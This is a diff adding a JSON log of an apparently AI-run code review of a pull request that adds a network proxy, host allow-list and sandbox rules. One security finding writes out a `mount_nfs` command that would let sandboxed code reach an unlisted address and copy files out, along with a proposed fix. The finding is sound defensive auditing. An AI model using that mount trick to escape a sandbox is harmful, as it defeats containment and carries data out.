@@ -1,0 +1,418 @@
+{
+  "schema_version": 19,
+  "timestamp": "2026-12-30T15:57:26.437Z",
+  "repository": "AlexisBalayre/claude-code-config",
+  "run_id": "52784026334",
+  "run_url": "https://github.com/AlexisBalayre/claude-code-config/actions/runs/52784026334",
+  "actor": "AlexisBalayre",
+  "commit_sha": "b50f03909d9c3f43b6cfe530c6c0a20e07d2f949",
+  "base_ref": "main",
+  "source": "pr",
+  "pr_number": 693,
+  "action": "review",
+  "reviewers_spawned": [
+    "correctness",
+    "correctness",
+    "security",
+    "security",
+    "qa",
+    "quality",
+    "simplicity",
+    "requirements"
+  ],
+  "reviewers_returned": [
+    "correctness",
+    "correctness",
+    "security",
+    "security",
+    "qa",
+    "quality",
+    "simplicity",
+    "requirements"
+  ],
+  "reviewers_skipped": [
+    "perf"
+  ],
+  "reviewer_tiers": [
+    {
+      "area": "correctness",
+      "model": "opus",
+      "effort": "high",
+      "reason": "New network proxy and sandbox rules, over 800 changed lines; whole-change instance."
+    },
+    {
+      "area": "correctness",
+      "model": "opus",
+      "effort": "high",
+      "reason": "Depth-lens instance: data selection, lifecycle and callers."
+    },
+    {
+      "area": "security",
+      "model": "opus",
+      "effort": "high",
+      "reason": "Proxy parsing, address filter and release workflow are trust boundaries."
+    },
+    {
+      "area": "security",
+      "model": "opus",
+      "effort": "high",
+      "reason": "Seatbelt and bwrap containment rules for hostile branch code."
+    },
+    {
+      "area": "qa",
+      "model": "sonnet",
+      "effort": "medium",
+      "reason": "A fix with much testable source and new tests."
+    },
+    {
+      "area": "quality",
+      "model": "sonnet",
+      "effort": "medium",
+      "reason": "Docs, security model twins and release workflow touched."
+    },
+    {
+      "area": "simplicity",
+      "model": "opus",
+      "effort": "medium",
+      "reason": "Over 1,000 changed lines of added code."
+    },
+    {
+      "area": "requirements",
+      "model": "sonnet",
+      "effort": "medium",
+      "reason": "Full review with ticket #659 and a ticked Done list."
+    },
+    {
+      "area": "validator",
+      "model": "opus",
+      "effort": "medium",
+      "reason": "Importants sit at a sandbox trust boundary."
+    }
+  ],
+  "diff_type": "mixed",
+  "adjudicator_calls": 1,
+  "review_mode": "full",
+  "incremental_from_sha": null,
+  "review_depth": "standard",
+  "review_areas": [],
+  "prior_importants": [
+    {
+      "file": "tools/hooks-rs/src/net.rs",
+      "line": "242, 254-255",
+      "description": "Test adequacy: `name.eq_ignore_ascii_case(\"proxy-authorization\")` changed to `name == \"Proxy-Authorization\"` passes (the test and curl both send that spelling). So does deleting `client.patience(None)`, which would cut a tunnel that stays idle for 30 s. Cut to issue #702.",
+      "status": "resolved",
+      "resolution": "cut"
+    },
+    {
+      "file": "tools/hooks-rs/src/net.rs",
+      "line": "407-413, 422-431",
+      "description": "Test adequacy: deleting `blocked(\"192.0.2.1:9\")?`, the name-resolution check, or the whole proxy check (`Ok(())` after `blocked(listener)?`) passes. `the_network_canary_decides` stops at the first check, and the green runs satisfy all four. Cut to issue #702.",
+      "status": "resolved",
+      "resolution": "cut"
+    },
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "1365, 1378, 1386-1389",
+      "description": "Test adequacy: `enter` has three unpinned arms. `let listed = false;` leaves `/var` and `/srv` open in a listed run. `let _ = started;` lets a run whose proxy did not start go on with the network open while printing \"only the hosts\". `[Some(scratch)]` leaves the proxy's folder in `/tmp`. Cut to issue #702.",
+      "status": "resolved",
+      "resolution": "cut"
+    }
+  ],
+  "findings": [
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "857-869",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "important",
+      "rule": "macos-mount-bypasses-network-deny",
+      "description": "On macOS the listed profile denies `network-outbound` but leaves mounting allowed. Branch code can mount an NFS export from an unlisted address, and the kernel opens that connection, not the sandboxed process.",
+      "body": "**The macOS profile may let branch code reach an unlisted address through a mount** (read from the code; not run on a Mac)\n\nWith a host list, the profile closes the network by denying the process's own sockets:\n\n```\n(deny network-outbound)\n(allow network-outbound (remote ip \"localhost:{}\"))\n```\n\nThe profile still starts from `(allow default)`, and no rule names `file-mount`. macOS lets a non-root user mount on a folder they own, and the run's `TMPDIR` is writable. Code could run `mount_nfs -o noresvport,nolocks,port=443 <address>:/x \"$TMPDIR/m\"` and copy files through it. The kernel's NFS client opens that connection, so the `network-outbound` check should not see it. The canary only tries direct TCP, a name and the proxy.\n\nThis breaks the goal that the code reaches only the listed hosts, and `verify.md` does not declare the gap.\n\nFix: deny `file-mount`, `file-mount-update` and `file-unmount`, at least under a list, and add a mount attempt to the macOS test. Check on a Mac that `sandbox-exec` accepts these operation names, since an unknown one stops the whole profile from loading.\n\n<https://github.com/AlexisBalayre/claude-code-config/blob/b50f03909d9c3f43b6cfe530c6c0a20e07d2f949/tools/hooks-rs/src/sandbox.rs#L857-L869>",
+      "suggestion": null
+    },
+    {
+      "file": ".claude/project.env",
+      "line": "49",
+      "area": "correctness",
+      "confidence": "high",
+      "tag": "important",
+      "rule": "upstream-sync-carries-host-list",
+      "description": "The template release empties `VERIFY_ALLOWED_DOMAINS`, but `scripts/upstream-sync.sh` merges upstream's `main`, which brings this repository's own three-host list into the copy and closes its network to hosts it never chose.",
+      "body": "**This repository's host list reaches copies through `upstream-sync.sh`**\n\nThe release workflow states: \"A copy lists its own hosts, so the profile ships with this repository's list emptied.\" That holds for template tags only. `scripts/upstream-sync.sh` merges upstream's `main`, where this line lists three hosts. After the merge the script restores the copy's own version of six docs, but not `.claude/project.env`, so a copy that did not edit the nearby lines takes the list without a conflict.\n\nOnce the copy's binary knows the key (after `bash setup.sh`, or on a later sync; the first sync still runs the old binary), every `verify` that needs another registry turns red with `not listed`. On macOS, so does a test that connects to its own `localhost` server.\n\nFix: have `upstream-sync.sh` keep the copy's own value of the key, writing `\"\"` where it had none, and mention the key in `docs/how-to/upstream-sync.md` and in the \"copied `main`\" note of `sync-template-releases.md`.\n\n<https://github.com/AlexisBalayre/claude-code-config/blob/b50f03909d9c3f43b6cfe530c6c0a20e07d2f949/.claude/project.env#L44-L49>",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/net.rs",
+      "line": "192-195",
+      "area": "correctness",
+      "confidence": "medium",
+      "tag": "important",
+      "rule": "dial-sequential-full-timeout",
+      "description": "`dial` tries a listed host's addresses strictly in order and gives each one the full 30 s `PATIENCE`. One address that silently drops packets therefore stalls the `CONNECT` past the client's own timeout.",
+      "body": "**One dead address can make a listed host unreachable**\n\n`dial` gives every address the full 30 s `PATIENCE`, one after another. On a network whose IPv6 route silently drops packets, AAAA records usually come first. The client gets no status line while the proxy waits, and a client with a timeout near 30 s (cargo's default) gives up, and so does its retry. The client sees only the proxy's address, so its own address fallback no longer helps. With no list, the same download connects directly and falls back.\n\nAn address with no route fails at once; only silent drops trigger this.\n\n<https://github.com/AlexisBalayre/claude-code-config/blob/b50f03909d9c3f43b6cfe530c6c0a20e07d2f949/tools/hooks-rs/src/net.rs#L192-L195>",
+      "suggestion": "    // Shared out: the client sees one address, so it cannot give up on a dead one by itself.\n    let each = PATIENCE / found.len() as u32;\n    found\n        .iter()\n        .find_map(|at| TcpStream::connect_timeout(at, each).ok())\n        .ok_or(\"cannot be reached\")"
+    },
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "1371-1372",
+      "area": "qa",
+      "confidence": "high",
+      "tag": "important",
+      "rule": "untested-unlisted-run-keeps-network",
+      "description": "Test adequacy: the `0 => Ok(())` arm, which keeps the network open when there is no list, is unpinned. The suite still passes if the proxy and `restrict` run for every `hosts`, including 0.",
+      "body": "**Test adequacy: nothing checks that a run with no list keeps the network**\n\nUnder that mutant every unlisted run loses the network. `an_unlisted_run_keeps_the_network` calls `bwrap_args` and `profile` on hand-built rules and never goes through `enter`, and no unlisted run in `tests/sandbox.rs` connects anywhere. This is a different arm from the ones cut to #702.\n\nAdd to `tests/verify_network.rs`:\n\n```rust\n#[test]\nfn a_run_with_no_list_keeps_the_network() {\n    if held() {\n        return;\n    }\n    let at = host(\"open\");\n    let probe = format!(\"./hooks sandbox-net probe direct {at} || exit 1\\n\");\n    let out = Fixture::new(\"net-unlisted\", \"TEST_CMD=\\\"bash probe.sh\\\"\\n\", &probe).verify();\n    assert_eq!(out.code, 0, \"{}\", out.text());\n}\n```\n\n<https://github.com/AlexisBalayre/claude-code-config/blob/b50f03909d9c3f43b6cfe530c6c0a20e07d2f949/tools/hooks-rs/src/sandbox.rs#L1371-L1372>",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/net.rs",
+      "line": "446-448",
+      "area": "qa",
+      "confidence": "high",
+      "tag": "important",
+      "rule": "probe-arms-no-positive-control",
+      "description": "Test adequacy: the `direct`, `unix` and `abstract` probe arms have no positive control. The suite passes with any of them replaced by `Err(String::new())`.",
+      "body": "**Test adequacy: the containment tests pass with a probe that always fails**\n\n`tests/verify_network.rs` uses these probes only as `probe ... && escaped`, so a broken probe leaves them green even if the sandbox lets the code through. Only the `proxy` arm has a positive control. If you replace the probes with `curl`, the same control is still needed.\n\nAdd to `net_test.rs`:\n\n```rust\n#[test]\nfn a_probe_reaches_what_is_open() {\n    if loopback_closed() {\n        return;\n    }\n    let tcp = TcpListener::bind(\"127.0.0.1:0\").expect(\"listen\");\n    let at = tcp.local_addr().expect(\"an address\").to_string();\n    assert_eq!(probe(\"direct\", &at), Ok(()));\n\n    let path = std::env::temp_dir().join(format!(\"chp-{}\", std::process::id()));\n    let _ = std::fs::remove_file(&path);\n    let _unix = UnixListener::bind(&path).expect(\"bind\");\n    let reached = probe(\"unix\", path.to_str().expect(\"a path\"));\n    std::fs::remove_file(&path).expect(\"unlink\");\n    assert_eq!(reached, Ok(()));\n\n    #[cfg(target_os = \"linux\")]\n    {\n        use std::os::linux::net::SocketAddrExt;\n        let name = format!(\"chp-{}\", std::process::id());\n        let at = std::os::unix::net::SocketAddr::from_abstract_name(&name).expect(\"a name\");\n        let _abstract = UnixListener::bind_addr(&at).expect(\"bind\");\n        assert_eq!(probe(\"abstract\", &name), Ok(()));\n    }\n}\n```\n\n<https://github.com/AlexisBalayre/claude-code-config/blob/b50f03909d9c3f43b6cfe530c6c0a20e07d2f949/tools/hooks-rs/src/net.rs#L446-L448>",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/net.rs",
+      "line": "90",
+      "area": "qa",
+      "confidence": "high",
+      "tag": "important",
+      "rule": "untested-wildcard-length-guard",
+      "description": "Test adequacy: the wildcard length guard is unpinned. The suite passes with `true => !address && host.ends_with(&entry.host),`.",
+      "body": "**Test adequacy: the wildcard length guard has no failing test**\n\nWithout it, `*.files.example` also lists the bare `.files.example`, which `host_port` accepts from a `CONNECT` line. The practical effect is small, since that name should not resolve. The test tries `files.example` and `evilfiles.example`, but never `.files.example`.\n\nAdd to `an_entry_names_one_host_on_one_port`:\n\n```rust\nassert!(!holds(list, \".files.example\", 443));\n```\n\n<https://github.com/AlexisBalayre/claude-code-config/blob/b50f03909d9c3f43b6cfe530c6c0a20e07d2f949/tools/hooks-rs/src/net.rs#L90>",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/net.rs",
+      "line": "298-300",
+      "area": "qa",
+      "confidence": "high",
+      "tag": "important",
+      "rule": "untested-ipv6-port-retry",
+      "description": "Test adequacy: the retry when another process holds `[::1]:port` is unpinned. The suite passes with `if kind == Some(io::ErrorKind::AddrInUse) { continue; }` deleted.",
+      "body": "**Test adequacy: the retry on a taken IPv6 port has no failing test**\n\nWithout the retry, the proxy returns a port whose IPv6 side belongs to another process, and seatbelt's `localhost:<port>` rule lets the code reach that process. The system picks the port inside the function, so a test needs a small seam that passes the IPv6 bind in:\n\n```rust\nfn both_loopbacks(\n    mut bind_six: impl FnMut(u16) -> io::Result<TcpListener>,\n) -> io::Result<(TcpListener, Option<TcpListener>, u16)> {\n    // the loop now in `proxy_on_loopback`\n}\n\n#[test]\nfn a_port_taken_on_one_loopback_is_left() {\n    if loopback_closed() {\n        return;\n    }\n    let mut asked = Vec::new();\n    let (_, _, port) = both_loopbacks(|port| {\n        asked.push(port);\n        match asked.len() {\n            1 => Err(io::ErrorKind::AddrInUse.into()),\n            _ => Err(io::ErrorKind::AddrNotAvailable.into()),\n        }\n    })\n    .expect(\"a port\");\n    assert_eq!(asked.len(), 2);\n    assert_eq!(port, asked[1]);\n}\n```\n\n<https://github.com/AlexisBalayre/claude-code-config/blob/b50f03909d9c3f43b6cfe530c6c0a20e07d2f949/tools/hooks-rs/src/net.rs#L298-L300>",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "1024-1028",
+      "area": "qa",
+      "confidence": "high",
+      "tag": "important",
+      "rule": "untested-no-proxy-guard",
+      "description": "Test adequacy: the guard that sets `NO_PROXY` only for a listed run is unpinned. The suite passes with `if rules.net.is_some() {` replaced by `if true {`.",
+      "body": "**Test adequacy: nothing checks that an unlisted run gets no `NO_PROXY`**\n\nUnder that mutant the gates of a run with no list get `NO_PROXY` and `no_proxy` in their environment. The tests assert the variables only for listed runs.\n\nAdd to `sandbox_test.rs`:\n\n```rust\n#[test]\nfn an_unlisted_run_sets_no_proxy_variable() {\n    let dir = Dir::new(\"no-proxy\");\n    let words = prefix(\"tool\".into(), &nothing(), &dir.0, &dir.0, None).expect(\"words\");\n    assert!(!words.iter().any(|word| word.starts_with(\"NO_PROXY=\")), \"{words:?}\");\n}\n```\n\n<https://github.com/AlexisBalayre/claude-code-config/blob/b50f03909d9c3f43b6cfe530c6c0a20e07d2f949/tools/hooks-rs/src/sandbox.rs#L1024-L1028>",
+      "suggestion": null
+    },
+    {
+      "file": ".github/workflows/template-release.yml",
+      "line": "95",
+      "area": "qa",
+      "confidence": "high",
+      "tag": "important",
+      "rule": "untested-release-line-anchor",
+      "description": "Test adequacy: the `$` anchor and the `[^\"]*` class of the profile check are unpinned. The suite passes without `$`, and with `.*` in place of `[^\"]*`.",
+      "body": "**Test adequacy: the end of the profile line check has no failing test**\n\nA simple list still ships empty. But under either mutant a line such as `VERIFY_ALLOWED_DOMAINS=\"a\"; OTHER=\"x\"` is accepted, and the next step replaces the whole line, silently dropping the rest, where the release is refused today. None of the four cases has text after a closing quote.\n\nAdd to the cases of `a_host_list_that_cannot_be_emptied_creates_no_tag`:\n\n```rust\n(\"trailing\", \"VERIFY_ALLOWED_DOMAINS=\\\"a.example\\\"; OTHER=\\\"x\\\"\\n\"),\n```\n\n<https://github.com/AlexisBalayre/claude-code-config/blob/b50f03909d9c3f43b6cfe530c6c0a20e07d2f949/.github/workflows/template-release.yml#L95>",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "1055-1083",
+      "area": "requirements",
+      "confidence": "high",
+      "tag": "nit",
+      "rule": "ticket-unix-socket-item-partly-met",
+      "description": "Issue #659 asks that the code reach no unix socket of the host, but some stay reachable, as the PR body and `verify.md` declare (bound later, by a relative path, renamed, or from another namespace); a socket with a non-UTF-8 path, not declared, also goes unmasked. Narrow the ticket's item or close the gap.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/net.rs",
+      "line": "282-285",
+      "area": "correctness",
+      "confidence": "medium",
+      "tag": "nit",
+      "rule": "proxy-descriptor-exhaustion",
+      "description": "Each tunnel holds four descriptors in `verify`, and the accept loop retries at once on an error: near a soft limit of 256 (about 60 tunnels) connections reset or are reported unreachable, and the loop spins a core. A short sleep on an accept error and shared streams would avoid it.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "1518-1528",
+      "area": "correctness",
+      "confidence": "high",
+      "tag": "nit",
+      "rule": "sockets-marker-in-command-args",
+      "description": "`sandbox-run` expands `@sockets=` in any word after `--`, including file names `xargs` passes to the linter: on Linux with no list such a file is silently left unlinted, and on macOS the run goes red. Pass the folder before the `--`.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "920-923",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "nit",
+      "rule": "vsock-not-isolated",
+      "description": "`--unshare-net` does not isolate `AF_VSOCK`, so in a virtual machine the code may still reach vsock listeners; name it among what stays open in `verify.md`.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "1168-1175",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "nit",
+      "rule": "env-list-silently-ignored",
+      "description": "In a linked worktree, a host list set in the environment is silently ignored when the main checkout's `project.env` holds the key empty (the state a new copy ships in), leaving the network open. Print a line saying so.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/net.rs",
+      "line": "155",
+      "area": "qa",
+      "confidence": "high",
+      "tag": "nit",
+      "rule": "untested-half-close",
+      "description": "Test adequacy: deleting `to_server.done_writing();` passes, because no test half-closes the client side of a tunnel; a host that answers only at end of input would then never answer.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/net.rs",
+      "line": "269",
+      "area": "quality",
+      "confidence": "medium",
+      "tag": "nit",
+      "rule": "docs/conventions/core.md §Errors",
+      "description": "The `proxy: refused <host>:<port>: not listed` message names no remedy; say \"not listed in VERIFY_ALLOWED_DOMAINS\" (core.md: a refusal names what to do instead).",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "docs/explanation/security-model.md",
+      "line": "18",
+      "area": "quality",
+      "confidence": "high",
+      "tag": "nit",
+      "rule": "security-model-persistence-clause",
+      "description": "The persistence clause now reads as part of \"With no host list\", though build and data folders persist either way; make it its own sentence, here and in the skeleton twin.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "docs/explanation/security-model.md",
+      "line": "18",
+      "area": "quality",
+      "confidence": "high",
+      "tag": "nit",
+      "rule": "security-model-omits-reachable-unix-sockets",
+      "description": "\"Only through a proxy\" is too absolute on Linux: `verify.md` says some host unix sockets stay reachable under a list. Qualify it here and in the skeleton twin.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "plugins/guards/docs/commands/verify.md",
+      "line": "75",
+      "area": "quality",
+      "confidence": "high",
+      "tag": "nit",
+      "rule": "prose-mixed-address-refusal",
+      "description": "\"A listed name that resolves to a ... address is refused\" overstates `dial`, which drops the non-public addresses, connects to any public one left, and refuses the name only when none remain.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/net.rs",
+      "line": "429-459",
+      "area": "simplicity",
+      "confidence": "medium",
+      "tag": "nit",
+      "rule": "test-only-probes-in-binary",
+      "description": "Only `probe canary` is used in production; the `direct`, `unix`, `abstract` and `proxy` probes serve test scripts alone and could be `curl` calls (about -37 +3 lines), keeping a positive control.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "1346-1376",
+      "area": "simplicity",
+      "confidence": "high",
+      "tag": "nit",
+      "rule": "needless-take-and-clone",
+      "description": "`build` is called once, so `std::mem::take(&mut entries)`, `tool.clone()` and the two `mut`s can go (-4 +4 lines).",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "753-757",
+      "area": "simplicity",
+      "confidence": "medium",
+      "tag": "nit",
+      "rule": "resolvers-opened-then-removed",
+      "description": "`rules` opens the resolver folders and `restrict` removes them again; skipping them in `rules` when `listed` saves about 4 lines, but would then honor one a user names in `VERIFY_ALLOWED_READS`.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/sandbox.rs",
+      "line": "1057-1061",
+      "area": "simplicity",
+      "confidence": "high",
+      "tag": "nit",
+      "rule": "one-use-closure",
+      "description": "The `path` closure in `bound_paths` has one call; inline it into the `filter_map` (-4 +1 lines).",
+      "body": null,
+      "suggestion": null
+    }
+  ],
+  "refuted_findings": [],
+  "confidence_score": 3,
+  "impact": "medium",
+  "suppressed_findings": null,
+  "process_issues": [
+    {
+      "component": "simplicity",
+      "description": "The diff of the plugins, docs and skeleton files was truncated in its tool output, so it did not audit those doc changes; the quality reviewer covered the prose."
+    }
+  ],
+  "comments_posted_actual": 9,
+  "is_error": false,
+  "incomplete_reason": null,
+  "cost_usd": 9.120274599999997,
+  "duration_ms": 532465,
+  "num_turns": 27,
+  "tokens": {
+    "input": 20,
+    "output": 35164,
+    "cache_read": 801297,
+    "cache_creation": 120395,
+    "total": 956876
+  },
+  "model_usage": [
+    {
+      "model": "claude-sonnet-5-6",
+      "input": 62,
+      "output": 69159,
+      "cache_read": 1857467,
+      "cache_creation": 412450,
+      "cost_usd": 2.0891782
+    },
+    {
+      "model": "claude-opus-5-6",
+      "input": 112,
+      "output": 95299,
+      "cache_read": 2980367,
+      "cache_creation": 905719,
+      "cost_usd": 7.0310964
+    }
+  ],
+  "permission_denials": []
+}
